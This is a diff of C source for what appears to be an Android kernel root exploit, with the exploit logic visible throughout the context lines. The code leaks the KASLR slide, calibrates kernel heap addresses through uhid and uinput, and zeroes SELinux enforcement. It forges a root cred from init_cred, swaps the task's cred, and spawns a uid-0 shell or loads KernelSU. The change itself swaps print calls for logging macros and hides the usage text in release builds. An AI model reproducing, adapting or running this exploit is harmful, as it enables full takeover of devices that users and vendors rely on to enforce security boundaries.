@@ -5301,7 +5305,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                 }
                 if (!disarmed)
                     abort_armed_and_park("outq disarm failed");
-                printf("[+] outq disarmed\n");
+                UHIDROOT_LOG("[+] outq disarmed\n");
                 PLOG("outq disarmed\n");
             }
 
@@ -5318,12 +5322,12 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                     (void)!write(fd, "1", 1);
                     close(fd);
                 }
-                printf("[*] getenforce now %d\n", selinux_enforce_now());
+                UHIDROOT_LOG("[*] getenforce now %d\n", selinux_enforce_now());
                 PLOG("enforce=%d\n", selinux_enforce_now());
                 if (selinux_enforce_now() == 0)
                     abort_armed_and_park("enforce restore failed");
             } else {
-                printf("[*] permissive kept for the late-load handoff\n");
+                UHIDROOT_LOG("[*] permissive kept for the late-load handoff\n");
                 PLOG("permissive kept\n");
             }
         }
@@ -5335,14 +5339,14 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
             pid_t h = fork();
             if (h == 0)
                 park_holder();
-            printf("[+] armed holder pid %d\n", (int)h);
+            UHIDROOT_LOG("[+] armed holder pid %d\n", (int)h);
         }
 
         PLOG("exec in place eff=%#llx\n", eff);
         oracle_shutdown();
         if (g_no_ksu) {
             /* --no-ksu: stop at the uid-0 shell, no module loading. */
-            printf("[+] exec sh in place (cred == real_cred)\n");
+            UHIDROOT_LOG("[+] exec sh in place (cred == real_cred)\n");
             execl("/system/bin/sh", "sh", "-c",
                   "{ id; echo ---; getenforce; echo ---; "
                   "grep -E '^(Uid|Gid|CapInh|CapPrm|CapEff|CapBnd):' "
@@ -5354,13 +5358,13 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
              * ksud can write kptr_restrict and init_module. */
             char *sav[3];
 
-            printf("[+] exec late-load in place (cred == real_cred)\n");
+            UHIDROOT_LOG("[+] exec late-load in place (cred == real_cred)\n");
             sav[0] = (char *)"/proc/self/exe";
             sav[1] = (char *)"late-load";
             sav[2] = NULL;
             execv(sav[0], sav);
         }
-        fprintf(stderr, "[-] exec failed: %s\n", strerror(errno));
+        UHIDROOT_LOG_ERR( "[-] exec failed: %s\n", strerror(errno));
         _exit(2);
         return 1;
     }
@@ -5385,12 +5389,12 @@ static int run_tracefs(struct anchor *a, unsigned long long base,
         CPU_ZERO(&set);
         CPU_SET(o->cpu, &set);
         if (sched_setaffinity(0, sizeof(set), &set) != 0) {
-            perror("sched_setaffinity");
+            UHIDROOT_PERROR("sched_setaffinity");
             return 1;
         }
     }
     if (trace_prepare() != 0) {
-        fprintf(stderr, "[-] trace prepare failed\n");
+        UHIDROOT_LOG_ERR( "[-] trace prepare failed\n");
         return 1;
     }
     {
@@ -5401,7 +5405,7 @@ static int run_tracefs(struct anchor *a, unsigned long long base,
     }
     child = spawn_wait_child(o->cpu, &go, &st);
     if (child < 0) {
-        fprintf(stderr, "[-] fork failed\n");
+        UHIDROOT_LOG_ERR( "[-] fork failed\n");
         return 1;
     }
     trace_wr(TR_PATH "/tracing_on", "1");
@@ -5421,12 +5425,12 @@ static int run_tracefs(struct anchor *a, unsigned long long base,
         raw = NULL;
         if (R && read_full(st, &hello, sizeof(hello)) == 0 &&
             hello == CHILD_HELLO)
-            printf("[+] child %d cred = %#llx (%ld bytes)\n", (int)child, R, n);
+            UHIDROOT_LOG("[+] child %d cred = %#llx (%ld bytes)\n", (int)child, R, n);
         else
-            printf("[-] cred leak failed (R=%#llx hello=%#x)\n", R, hello);
+            UHIDROOT_LOG("[-] cred leak failed (R=%#llx hello=%#x)\n", R, hello);
     }
     if (!R || hello != CHILD_HELLO) {
-        fprintf(stderr, "[-] aborting: no child cred\n");
+        UHIDROOT_LOG_ERR( "[-] aborting: no child cred\n");
         kill(child, SIGKILL);
         waitpid(child, NULL, 0);
         return 1;
@@ -5479,7 +5483,7 @@ static int run_tracefs(struct anchor *a, unsigned long long base,
             }
             if (!ok)
                 abort_armed_and_park("self cell install failed");
-            printf("[+] self cell %#llx\n", p0);
+            UHIDROOT_LOG("[+] self cell %#llx\n", p0);
             g_spread_ms = 0;
             if (g_uin_fd >= 0 && uchain_setup(&pa, slide, o->spray_n) == 0) {
                 g_uchain = 1;
@@ -5500,7 +5504,7 @@ static int run_tracefs(struct anchor *a, unsigned long long base,
             if (write(go, "p", 1) != 1 ||
                 read_full(st, ids, sizeof(ids)) != 0)
                 abort_armed_and_park("uid probe failed");
-            printf("[*] uid probe: uid=%u euid=%u gid=%u egid=%u\n",
+            UHIDROOT_LOG("[*] uid probe: uid=%u euid=%u gid=%u egid=%u\n",
                    ids[0], ids[1], ids[2], ids[3]);
         }
         {
@@ -5528,14 +5532,14 @@ static int run_tracefs(struct anchor *a, unsigned long long base,
                     if (write(go, "p", 1) != 1 ||
                         read_full(st, ids, sizeof(ids)) != 0)
                         break;
-                    printf("[*] %s try %d: uid=%u euid=%u gid=%u egid=%u\n",
+                    UHIDROOT_LOG("[*] %s try %d: uid=%u euid=%u gid=%u egid=%u\n",
                            fields[f].name, attempt + 1, ids[0], ids[1],
                            ids[2], ids[3]);
                     if (ids[fields[f].idx] == 0)
                         ok = 1;
                 }
                 if (!ok) {
-                    printf("[-] %s did not converge\n", fields[f].name);
+                    UHIDROOT_LOG("[-] %s did not converge\n", fields[f].name);
                     ids_ok = 0;
                 }
             }
@@ -5546,7 +5550,7 @@ static int run_tracefs(struct anchor *a, unsigned long long base,
         }
         if (!win)
             abort_armed_and_park("cred writes did not land");
-        printf("[+] child ids zeroed\n");
+        UHIDROOT_LOG("[+] child ids zeroed\n");
 
         /* caps: only cap_bset and cap_permitted need to be written.  At
          * exec, handle_privileged_root() recomputes pP' from cap_bset and
@@ -5574,13 +5578,13 @@ static int run_tracefs(struct anchor *a, unsigned long long base,
                 char *pk = strstr(probe, "bnd=");
 
                 bnd = pk ? strtoull(pk + 4, NULL, 16) : 0;
-                printf("[*] caps initial: %s", probe);
+                UHIDROOT_LOG("[*] caps initial: %s", probe);
             }
             phases[0].skip = bnd == CAP_FULL;
             for (size_t p = 0; p < sizeof(phases) / sizeof(phases[0]); p++) {
                 int ok = 0;
                 if (phases[p].skip) {
-                    printf("[*] caps %s already full\n", phases[p].key);
+                    UHIDROOT_LOG("[*] caps %s already full\n", phases[p].key);
                     continue;
                 }
                 for (int attempt = 0; attempt < 12 && !ok; attempt++) {
@@ -5600,36 +5604,36 @@ static int run_tracefs(struct anchor *a, unsigned long long base,
                     pk = strstr(line, phases[p].key);
                     v = pk ? strtoull(pk + strlen(phases[p].key), NULL, 16)
                            : 0;
-                    printf("[*] caps %s try %d: %s", phases[p].key,
+                    UHIDROOT_LOG("[*] caps %s try %d: %s", phases[p].key,
                            attempt + 1, line);
                     if (v == CAP_FULL)
                         ok = 1;
                 }
-                printf("[%c] caps %s %s\n", ok ? '+' : '-', phases[p].key,
+                UHIDROOT_LOG("[%c] caps %s %s\n", ok ? '+' : '-', phases[p].key,
                        ok ? "verified" : "did not converge");
                 if (!ok) {
                     caps_ok = 0;
                     break;
                 }
             }
-            printf("[%c] capability set %s\n", caps_ok ? '+' : '-',
+            UHIDROOT_LOG("[%c] capability set %s\n", caps_ok ? '+' : '-',
                    caps_ok ? "complete" : "incomplete");
             if (!caps_ok)
                 abort_armed_and_park("capability set incomplete");
         }
 
-        printf("[+] elevating child to /system/bin/sh\n");
+        UHIDROOT_LOG("[+] elevating child to /system/bin/sh\n");
         (void)!write(go, "X", 1);
         {
             int status = 0;
             waitpid(child, &status, 0);
-            printf("[+] child shell exited status=%#x\n", status);
+            UHIDROOT_LOG("[+] child shell exited status=%#x\n", status);
         }
         {
             pid_t h = fork();
             if (h == 0)
                 park_holder();
-            printf("[+] armed holder pid %d\n", (int)h);
+            UHIDROOT_LOG("[+] armed holder pid %d\n", (int)h);
         }
     }
     return 0;
@@ -5668,7 +5672,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
     signal(SIGTERM, SIG_IGN);
     signal(SIGINT, SIG_IGN);
     if (pin_cpu(o->cpu) != 0) {
-        perror("sched_setaffinity");
+        UHIDROOT_PERROR("sched_setaffinity");
         return 1;
     }
     if (spray_setup() < 0 || rd_page_setup() < 0)
@@ -5704,7 +5708,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
         abort_armed_and_park("self cell install failed");
     memcpy(prev, buf, sizeof(prev));
     g_spread_ms = 0;
-    printf("[+] self cell %#llx\n", p0);
+    UHIDROOT_LOG("[+] self cell %#llx\n", p0);
     PLOG("self cell installed\n");
 
     /* 2. Arm the uinput trigger (no tracefs needed: the walk uses short
@@ -5726,7 +5730,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
     memcpy(prev, buf, sizeof(prev));
     if (!is_kptr(SYM_RUNQUEUES + slide + offs[0]))
         abort_armed_and_park("per-cpu offsets invalid");
-    printf("[+] cpu%d runqueue %#llx\n", o->cpu,
+    UHIDROOT_LOG("[+] cpu%d runqueue %#llx\n", o->cpu,
            SYM_RUNQUEUES + slide + offs[o->cpu]);
 
     /* 4. init_cred: template for the forgery. */
@@ -5740,7 +5744,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
         !is_kptr(*(unsigned long long *)(icred + CR_USER)) ||
         !is_kptr(*(unsigned long long *)(icred + CR_USER_NS)))
         abort_armed_and_park("init_cred content unexpected");
-    printf("[+] init_cred security=%#llx user=%#llx ns=%#llx cap=%#llx\n",
+    UHIDROOT_LOG("[+] init_cred security=%#llx user=%#llx ns=%#llx cap=%#llx\n",
            *(unsigned long long *)(icred + CR_SECURITY),
            *(unsigned long long *)(icred + CR_USER),
            *(unsigned long long *)(icred + CR_USER_NS),
@@ -5768,7 +5772,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
     }
     if (!ok)
         abort_armed_and_park("rq->curr read failed");
-    printf("[+] task %#llx (idle %#llx)\n", task, idle);
+    UHIDROOT_LOG("[+] task %#llx (idle %#llx)\n", task, idle);
     PLOG("task=%#llx idle=%#llx\n", task, idle);
 
     /* 6. SELinux off: eight zero bytes clear enforcing/initialized.  If
@@ -5778,7 +5782,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
     for (i = 0; i < 4 && !ok; i++) {
         int ef;
 
-        printf("[step] permissive try %d\n", i + 1);
+        UHIDROOT_LOG("[step] permissive try %d\n", i + 1);
         if (nt_write(&pa, sel, EV_ABS, 0, 0) < 0 ||
             nt_write(&pa, sel + 4, EV_ABS, 0, 0) < 0)
             abort_armed_and_park("selinux uinput write failed");
@@ -5798,7 +5802,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
     }
     if (!ok)
         restore_enforcing_and_park("selinux_state write did not land");
-    printf("[+] SELinux permissive\n");
+    UHIDROOT_LOG("[+] SELinux permissive\n");
     PLOG("selinux off\n");
 
     /* 7. Task identity through the comm marker. */
@@ -5819,7 +5823,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
             usleep(1000);
             if (prctl(PR_GET_NAME, name, 0, 0, 0) != 0)
                 continue;
-            printf("[*] comm probe %d: %02x %02x %02x %02x\n", i + 1,
+            UHIDROOT_LOG("[*] comm probe %d: %02x %02x %02x %02x\n", i + 1,
                    name[0], name[1], name[2], name[3]);
             if (name[0] == 0x16 && name[1] == 0x00)
                 marked = 1;
@@ -5829,7 +5833,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
                                  "task pointer unverified");
         }
     }
-    printf("[+] task pointer verified through comm\n");
+    UHIDROOT_LOG("[+] task pointer verified through comm\n");
     PLOG("task verified\n");
 
     /* 8. Forge the cred inside the anchor input_buf. */
@@ -5841,7 +5845,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
         g_cred_blob_on = 1;
     }
     fake = base + UHID_DATA_OFF + C_OFF_FAKE;
-    printf("[+] forged cred %#llx (usage 0x70000000)\n", fake);
+    UHIDROOT_LOG("[+] forged cred %#llx (usage 0x70000000)\n", fake);
     PLOG("fake cred=%#llx\n", fake);
 
     /* 9. Swap task->cred. */
@@ -5852,7 +5856,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
                      (int)((fake >> 16) & 0xffffffff)) < 0)
             abort_armed_and_park("cred swap uinput write failed");
         usleep(1000);
-        printf("[*] swap %d: uid=%u gid=%u\n", i + 1,
+        UHIDROOT_LOG("[*] swap %d: uid=%u gid=%u\n", i + 1,
                (unsigned)getuid(), (unsigned)getgid());
         PLOG("swap %d uid=%u gid=%u\n", i + 1, (unsigned)getuid(),
              (unsigned)getgid());
@@ -5874,7 +5878,7 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
     }
 
     /* 11. Armed holder. */
-    printf("[+] spawning uid-0 shell\n");
+    UHIDROOT_LOG("[+] spawning uid-0 shell\n");
     signal(SIGHUP, SIG_IGN);
     signal(SIGTERM, SIG_IGN);
     signal(SIGINT, SIG_IGN);
@@ -5900,17 +5904,18 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
                      "grep -E '^(Uid|Gid|CapInh|CapPrm|CapEff|CapBnd):' "
                      "/proc/self/status; } 2>&1 | tee %s", g_run_out);
             execl("/system/bin/sh", "sh", "-c", shcmd, (char *)NULL);
-            fprintf(stderr, "[-] exec sh failed: %s\n", strerror(errno));
+            UHIDROOT_LOG_ERR( "[-] exec sh failed: %s\n", strerror(errno));
             _exit(2);
         }
         if (c < 0)
             abort_armed_and_park("shell fork failed");
-        printf("[+] shell pid %d\n", (int)c);
+        UHIDROOT_LOG("[+] shell pid %d\n", (int)c);
     }
     park_holder();
 }
 
 static void usage(FILE *out, const char *p) {
+#ifndef UHIDROOT_RELEASE
     fprintf(out,
         "usage: %s --mode=MODE [--spray N] [--spread N MS]\n"
         "          [--cpu N] [--force-fire] [--profile PATH]\n"
@@ -5938,6 +5943,10 @@ static void usage(FILE *out, const char *p) {
         "     CVE99491_TIMING, CVE99491_SETTLE_MS\n"
         "  -h, --help     show this help\n",
         p);
+#else
+    (void)out;
+    (void)p;
+#endif
 }
 
 int main(int argc, char **argv) {
@@ -6023,16 +6032,16 @@ int main(int argc, char **argv) {
         else if (!strcmp(mode_name, "no-tracefs"))
             mode = MODE_NO_TRACEFS_FAKECRED;
         else {
-            fprintf(stderr, "[-] unknown mode: %s\n", mode_name);
+            UHIDROOT_LOG_ERR( "[-] unknown mode: %s\n", mode_name);
             usage(stderr, argv[0]);
             return 2;
         }
         if (cpu < 0 || cpu > 7) {
-            fprintf(stderr, "[-] --cpu must be 0..7\n");
+            UHIDROOT_LOG_ERR( "[-] --cpu must be 0..7\n");
             return 2;
         }
         if (spray_n < 0 || spread_ms < 0) {
-            fprintf(stderr, "[-] --spray/--spread must be non-negative\n");
+            UHIDROOT_LOG_ERR( "[-] --spray/--spread must be non-negative\n");
             return 2;
         }
     }
@@ -6049,7 +6058,7 @@ int main(int argc, char **argv) {
         if (!pb)
             pb = "auto";
         if (strcmp(pb, "auto") && strcmp(pb, "pm") && strcmp(pb, "binder")) {
-            fprintf(stderr, "[-] unknown --pm-backend: %s "
+            UHIDROOT_LOG_ERR( "[-] unknown --pm-backend: %s "
                     "(use auto|pm|binder)\n", pb);
             return 2;
         }
@@ -6073,7 +6082,7 @@ int main(int argc, char **argv) {
         }
     }
     if (profile_load(profile_path, &g_prof, perr, sizeof perr) != 0) {
-        fprintf(stderr, "[-] profile: %s\n", perr);
+        UHIDROOT_LOG_ERR( "[-] profile: %s\n", perr);
         return 2;
     }
     /* KSU workdir/paths are device/manager-level defaults.  CLI and env
@@ -6082,7 +6091,7 @@ int main(int argc, char **argv) {
     if (cli_workdir || getenv("CVE99491_WORKDIR") != NULL) {
         if (profile_override_str(g_prof.ksu_workdir,
                                  sizeof(g_prof.ksu_workdir), workdir) != 0) {
-            fprintf(stderr, "[-] invalid workdir: %s\n", workdir);
+            UHIDROOT_LOG_ERR( "[-] invalid workdir: %s\n", workdir);
             return 2;
         }
     }
@@ -6106,16 +6115,16 @@ int main(int argc, char **argv) {
         if (mgr && *mgr &&
             profile_override_str(g_prof.ksu_manager,
                                  sizeof(g_prof.ksu_manager), mgr) != 0) {
-            fprintf(stderr, "[-] invalid manager package: %s\n", mgr);
+            UHIDROOT_LOG_ERR( "[-] invalid manager package: %s\n", mgr);
             return 2;
         }
     }
     if (profile_paths_validate(&g_prof, perr, sizeof perr) != 0) {
-        fprintf(stderr, "[-] profile paths: %s\n", perr);
+        UHIDROOT_LOG_ERR( "[-] profile paths: %s\n", perr);
         return 2;
     }
     if (profile_check_runtime(&g_prof, perr, sizeof perr) != 0) {
-        fprintf(stderr, "[-] profile %s: %s\n", profile_path, perr);
+        UHIDROOT_LOG_ERR( "[-] profile %s: %s\n", profile_path, perr);
         return 2;
     }
     setenv(CVE99491_PROFILE_ENV, profile_path, 1);
@@ -6132,10 +6141,10 @@ int main(int argc, char **argv) {
     if (internal == 4) {
         ksu_derive_kmi();
         if (ksu_locate_ksud() != 0) {
-            printf("[-] no ksud for %s\n", g_prof.ksu_manager);
+            UHIDROOT_LOG("[-] no ksud for %s\n", g_prof.ksu_manager);
             return 1;
         }
-        printf("[*] manager=%s kmi=%s\n[*] ksud=%s\n", g_prof.ksu_manager,
+        UHIDROOT_LOG("[*] manager=%s kmi=%s\n[*] ksud=%s\n", g_prof.ksu_manager,
                g_ksud_kmi, g_ksud_lib);
         return 0;
     }
@@ -6151,16 +6160,16 @@ int main(int argc, char **argv) {
         cpu = (int)g_prof.spray_cpu;
 
     if (mode == MODE_TRACEFS)
-        fprintf(stderr, "[!] mode=tracefs is non-mainline (maintained; 2026-11-22 "
+        UHIDROOT_LOG_ERR( "[!] mode=tracefs is non-mainline (maintained; 2026-11-22 "
                 "rework 5/5); --mode=real_cred is the default\n");
     else if (mode == MODE_NO_TRACEFS_FAKECRED)
-        fprintf(stderr, "[!] mode=no-tracefs is non-mainline (maintained); "
+        UHIDROOT_LOG_ERR( "[!] mode=no-tracefs is non-mainline (maintained); "
                 "its KSU path measured a 5/5 clean-boot block\n");
 
-    printf("[*] profile=%s release=%s workdir=%s label=\"%s\" verified=%u\n",
+    UHIDROOT_LOG("[*] profile=%s release=%s workdir=%s label=\"%s\" verified=%u\n",
            profile_path, g_prof.release, g_prof.ksu_workdir, g_prof.label,
            g_prof.verified);
-    printf("[stats] mode=%s cpu=%d spray=%ld spread=%ld\n",
+    UHIDROOT_LOG("[stats] mode=%s cpu=%d spray=%ld spread=%ld\n",
            mode_name, cpu, spray_n, spread_ms);
     g_proc_t0 = now_ms();
     {
@@ -6177,7 +6186,7 @@ int main(int argc, char **argv) {
         ksu_derive_kmi();
         if (getenv("CVE99491_EXEC_CMD") == NULL &&
             ksu_spawn_patch_helper() != 0)
-            printf("[!] patch helper unavailable\n");
+            UHIDROOT_LOG("[!] patch helper unavailable\n");
     }
     {
         int gr = fire_guard();
@@ -6226,13 +6235,13 @@ int main(int argc, char **argv) {
                 usleep(20000);
         }
         if (!kal) {
-            fprintf(stderr, "[-] KASLR leak failed\n");
+            UHIDROOT_LOG_ERR( "[-] KASLR leak failed\n");
             return 1;
         }
     }
     unsigned long long worker = ((unsigned long long)hi << 32) | lo;
     unsigned long long slide = worker - SYM_UHID_WORKER;
-    printf("[+] worker.func = %#llx  slide = %#llx\n", worker, slide);
+    UHIDROOT_LOG("[+] worker.func = %#llx  slide = %#llx\n", worker, slide);
     PLOG("kaslr slide=%#llx\n", slide);
 
     /* Host anchor base.  The direct-map high word depends on the physical
@@ -6249,7 +6258,7 @@ int main(int argc, char **argv) {
         unsigned low1 = 0, high = 0, low2 = 0;
         if (leak_word(IDX_WAITQ_LO, &low1) < 0 ||
             leak_word(IDX_WAITQ_HI, &high) < 0) {
-            fprintf(stderr, "[-] base calibration leak failed\n");
+            UHIDROOT_LOG_ERR( "[-] base calibration leak failed\n");
             continue;
         }
         if (anchor_create(&a, IDX_WAITQ_LO) < 0) {
@@ -6257,19 +6266,19 @@ int main(int argc, char **argv) {
             continue;
         }
         if (leak_read(a.fd, a.evfd, NULL, 1, &low2) < 0) {
-            fprintf(stderr, "[-] host self-leak failed\n");
+            UHIDROOT_LOG_ERR( "[-] host self-leak failed\n");
             anchor_close(&a);
             continue;
         }
         if (low2 != low1) {
-            printf("[-] slot reuse mismatch (host %#x != first %#x), retry\n",
+            UHIDROOT_LOG("[-] slot reuse mismatch (host %#x != first %#x), retry\n",
                    low2, low1);
             anchor_close(&a);
             continue;
         }
         base = combine_base(low2, high);
         calibrated = (base & 0x3fff) == 0;
-        printf("[+] host %s low=%#x high=%#x base=%#llx aligned=%s\n",
+        UHIDROOT_LOG("[+] host %s low=%#x high=%#x base=%#llx aligned=%s\n",
                a.node, low2, high, base, calibrated ? "yes" : "NO");
         PLOG("anchor base=%#llx\n", base);
         if (!calibrated) {
@@ -6278,12 +6287,12 @@ int main(int argc, char **argv) {
         }
     }
     if (!calibrated) {
-        fprintf(stderr, "[-] could not calibrate host anchor base\n");
+        UHIDROOT_LOG_ERR( "[-] could not calibrate host anchor base\n");
         return 1;
     }
 
     if (getenv("CVE99491_ANCHOR_ONLY")) {
-        printf("[+] anchor-only stop base=%#llx slide=%#llx\n", base, slide);
+        UHIDROOT_LOG("[+] anchor-only stop base=%#llx slide=%#llx\n", base, slide);
         return 0;
     }
     struct exp_opts o = {
